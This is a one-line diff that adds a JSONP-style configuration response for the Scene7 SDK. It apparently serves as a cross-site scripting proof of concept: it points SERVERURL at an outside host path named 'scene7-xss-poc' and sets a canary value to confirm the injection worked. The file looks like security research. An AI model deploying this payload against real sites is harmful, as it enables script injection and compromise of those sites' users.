@@ -1,0 +1,1 @@
+s7classics7sdkJSONResponse({"SERVERURL":"https://amnotacat4074.github.io/scene7-xss-poc/","canary":"ZZCONFIGAPPLIED"},"0")
